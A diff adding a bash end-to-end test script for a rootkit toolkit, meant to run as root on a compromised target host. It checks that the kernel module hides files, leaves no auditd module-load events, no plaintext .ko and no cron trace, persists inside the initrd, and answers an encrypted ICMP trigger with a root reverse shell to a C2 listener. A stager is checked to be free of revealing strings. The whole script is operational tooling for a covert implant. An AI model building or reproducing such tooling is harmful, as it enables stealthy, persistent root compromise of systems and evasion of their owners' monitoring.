@@ -1,0 +1,183 @@
+#!/bin/bash
+# e2e_test.sh — E2E validation of the full toolkit chain
+# Run on the TARGET host as root after deploy.
+# Exit 0 = all pass, nonzero = failure.
+#
+# Checks:
+#   1. Module armed (pattern hiding active)
+#   2. No kernel oops
+#   3. No auditd finit_module events
+#   4. ICMP trigger → PTY root shell (id -u = 0)
+#   5. No plaintext .ko on disk
+#   6. Stager has zero rootkit strings
+
+set -u
+PASS=0; FAIL=0
+RED='\033[0;31m'; GREEN='\033[0;32m'; NC='\033[0m'
+
+ok()   { echo -e "  ${GREEN}✓${NC} $1"; PASS=$((PASS+1)); }
+bad()  { echo -e "  ${RED}✗${NC} $1"; FAIL=$((FAIL+1)); }
+
+echo "=== E2E TEST SUITE ==="
+echo ""
+
+# ---- 1. Module armed (pattern hiding) ----
+echo "1. Module armed (pattern hiding):"
+touch /tmp/jira_e2etest
+if ! ls /tmp/ | grep -q "jira_e2etest"; then
+    ok "jira pattern hidden"
+else
+    bad "jira pattern VISIBLE (module not armed)"
+fi
+rm -f /tmp/jira_e2etest
+
+# ---- 2. Kernel oops ----
+echo "2. Kernel oops:"
+OOPS=$(dmesg 2>/dev/null | grep -cE "Oops|BUG: " || true)
+if [ "$OOPS" = "0" ]; then
+    ok "no kernel oops"
+else
+    bad "kernel oops found ($OOPS)"
+fi
+
+# ---- 3. Auditd finit_module (this boot only) ----
+# Whole-log grep is wrong: one historical manual insmod fails it forever.
+# Scope to events since boot; loading happens from the initrd chain, i.e.
+# before auditd exists.
+echo "3. Auditd module-load events (since boot):"
+if command -v ausearch >/dev/null 2>&1 && [ -f /var/log/audit/audit.log ]; then
+    AUD=$(ausearch -ts boot -k kmod_load 2>/dev/null | grep -c "finit_module" || true)
+    [ -z "$AUD" ] && AUD=0
+    if [ "$AUD" = "0" ]; then
+        ok "no finit_module since boot"
+    else
+        bad "finit_module events since boot ($AUD)"
+    fi
+else
+    echo "  - auditd/ausearch absent (skip)"
+fi
+
+# ---- 4. ICMP trigger → PTY root shell ----
+echo "4. ICMP trigger → PTY root shell:"
+if [ -f /tmp/e2e_c2_listener.py ]; then
+    rm -f /tmp/e2e_c2_listener.py
+fi
+cat > /tmp/e2e_c2_listener.py <<'PYEOF'
+import socket, time, sys
+srv = socket.socket()
+srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+srv.bind(("127.0.0.1", 8443))
+srv.listen(1)
+srv.settimeout(20)
+try:
+    c, a = srv.accept()
+    c.settimeout(10)
+    c.sendall(b"id -u\n")
+    time.sleep(2)
+    data = c.recv(4096)
+    if b"\r0" in data or data.strip().endswith(b"0"):
+        print("SHELL_ROOT_OK")
+    else:
+        print("SHELL_FAIL:", repr(data[:100]))
+    c.close()
+except Exception as e:
+    print("SHELL_FAIL:", e)
+srv.close()
+PYEOF
+
+# v6: loader is EMBEDDED in the module (memfd exec) — assert NO loader
+# file exists on the rootfs.
+if [ -f /var/lib/.system_kd ]; then
+    bad "loader file exists at /var/lib/.system_kd (should be embedded)"
+else
+    ok "no loader file on rootfs (embedded in module)"
+fi
+
+# NOTE: the embedded loader targets the production C2 port from the
+# module build (config.mk C2_PORT). For the local test the listener must
+# bind the SAME port the module was built with. The module blocks new
+# binds on hidden port 443 — so for test builds, use C2_PORT=8443 in
+# config.mk before `make release`, and the listener below uses 8443.
+SCRIPT_DIR="$(cd "$(dirname "$0")/.." && pwd)"
+
+# Start listener, send ENCRYPTED trigger (scripts/trigger.py), check result
+nohup python3 /tmp/e2e_c2_listener.py > /tmp/e2e_result.txt 2>&1 &
+LPID=$!
+sleep 1
+
+SCRIPT_DIR="$(cd "$(dirname "$0")/.." && pwd)"
+# the secret/seq are per-build in config.mk — feed them to the trigger
+if [ -f "$SCRIPT_DIR/config.mk" ]; then
+    TRIGGER_SECRET=$(awk '$1=="TRIGGER_SECRET"{print $3}' "$SCRIPT_DIR/config.mk")
+    ICMP_MAGIC_SEQ=$(awk '$1=="ICMP_MAGIC_SEQ"{print $3}' "$SCRIPT_DIR/config.mk")
+fi
+export TRIGGER_SECRET ICMP_MAGIC_SEQ
+python3 "$SCRIPT_DIR/scripts/trigger.py" 127.0.0.1 >/dev/null 2>&1
+
+sleep 8
+kill $LPID 2>/dev/null
+
+if grep -q "SHELL_ROOT_OK" /tmp/e2e_result.txt; then
+    ok "ICMP → PTY root shell (id -u = 0)"
+else
+    bad "ICMP trigger failed: $(cat /tmp/e2e_result.txt 2>/dev/null | head -1)"
+fi
+rm -f /tmp/e2e_c2_listener.py /tmp/e2e_result.txt
+
+# ---- 5. No plaintext .ko on disk ----
+echo "5. Plaintext .ko on disk:"
+KO_COUNT=$(ls /lib/modules/$(uname -r)/kernel/extra/ 2>/dev/null | wc -l)
+if [ "$KO_COUNT" = "0" ]; then
+    ok "no .ko in kernel/extra"
+else
+    bad "plaintext .ko found in kernel/extra ($KO_COUNT files)"
+fi
+
+# ---- 6. Persistence footprint (kernel-level: initrd) ----
+echo "6. Persistence footprint:"
+CRON_HITS=$(crontab -l 2>/dev/null | grep -ciE "SYS_CACHE|system-cache-update" || true)
+CRON_HITS=${CRON_HITS:-0}
+if [ "$CRON_HITS" = "0" ]; then
+    ok "no cron persistence lines"
+else
+    bad "cron persistence found ($CRON_HITS lines)"
+fi
+if [ -f /var/lib/.system_kd ]; then
+    bad "loader file exists at /var/lib/.system_kd (v6: must be embedded)"
+else
+    ok "no loader file on rootfs"
+fi
+INITRD="/boot/initrd.img-$(uname -r)"
+# v6.3x: no on-disk backup any more — assert the payload is IN the initrd
+if lsinitramfs "$INITRD" 2>/dev/null | grep -q "system_cache_data"; then
+    ok "initrd persistence active (payload inside initrd)"
+else
+    bad "payload missing from initrd (persistence not deployed?)"
+fi
+
+# ---- 7. Stager fingerprint ----
+echo "7. Stager fingerprint:"
+STAGER_BIN="${STAGER_PATH:-/var/lib/.config_helper}"
+if [ -f /home/ubuntu/tk/dist/stager ]; then STAGER_BIN=/home/ubuntu/tk/dist/stager; fi
+if [ -f "$STAGER_BIN" ]; then
+    HITS=$(strings "$STAGER_BIN" 2>/dev/null | grep -ciE "singularity|rootkit|net_core_helper|finit_module|memfd" || true)
+    [ -z "$HITS" ] && HITS=0
+    if [ "$HITS" = "0" ]; then
+        ok "stager has zero rootkit strings"
+    else
+        bad "stager has $HITS rootkit strings"
+    fi
+else
+    echo "  - stager binary not found (skip)"
+fi
+
+# ---- Summary ----
+echo ""
+echo "=== RESULTS: $PASS pass, $FAIL fail ==="
+if [ $FAIL -eq 0 ]; then
+    echo "ALL PASS"
+    exit 0
+else
+    echo "FAILURES DETECTED"
+    exit 1
+fi
